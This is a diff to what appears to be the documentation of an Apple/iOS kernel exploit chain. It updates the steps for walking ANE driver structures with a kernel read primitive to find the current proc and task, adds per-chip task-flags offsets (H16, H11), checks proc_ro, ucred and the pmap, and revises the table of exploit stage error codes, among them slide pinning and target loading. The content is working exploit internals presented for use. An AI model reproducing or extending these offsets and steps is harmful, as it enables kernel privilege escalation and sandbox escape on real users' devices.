@@ -45,7 +45,8 @@ post-exploit feature (`pe/vfs.m`, `pe/sbx.m`, `pe/apfs.m`, `decrypt.m`, `TaskRop
 6. `krw_find_task()`: `P = kread64(g_ANEDriver)` (per-profile address + slide); walk
    `P+0x798` buckets (`P+0x7a0` count, `P+0x7c8` lock); bucket node → `cc = kread64(node+0x18)`;
    match `cc+0xe8` low32 == `getpid()`; `task = kread64(cc+0xe0)`; `proc = task − 0x768`.
-7. Verify `proc+0x60` pid and `task+0x6c8 & 1`; `proc+0x18 → proc_ro`; `proc_ro+0x00 ==
+7. Verify `proc+0x60` pid and `task+t_flags & 1` (per-profile flags offset:
+   `0x6c8` on H16, `0x6b0` on H11); `proc+0x18 → proc_ro`; `proc_ro+0x00 ==
    proc`; `proc_ro+0x08 == task`; `proc_ro+0x30 → ucred`; `ucred+0x18 == geteuid()`;
    `ucred+0x1c == getuid()`; `task+0x28 → vm_map`; `vm_map+0x58 → pmap`;
    `kernel_pmap` (per-profile address + slide) with `tte`/`ttep` at `+0`/`+8`.
@@ -64,7 +65,7 @@ Returns `0` on success, or a negative stage code:
 | `-7` | slide pin failed (probabilistic; retry) |
 | `-8` / `-9` / `-10` | calB load failed / Target A load failed / Target A mismatch |
 | `-11` | ANE hash walk failed |
-| `-12` / `-13` | proc pid/flag read failed / pid or flag mismatch |
+| `-12` / `-13` | proc pid/task flags read failed / pid or task flags bit 0 mismatch |
 | `-14` / `-15` | proc_ro/vm_map read failed / not canonical |
 | `-16` / `-17` | proc_ro back/owner/ucred read failed / verification failed |
 | `-18` / `-19` | ucred uid reads failed / uid/euid mismatch |
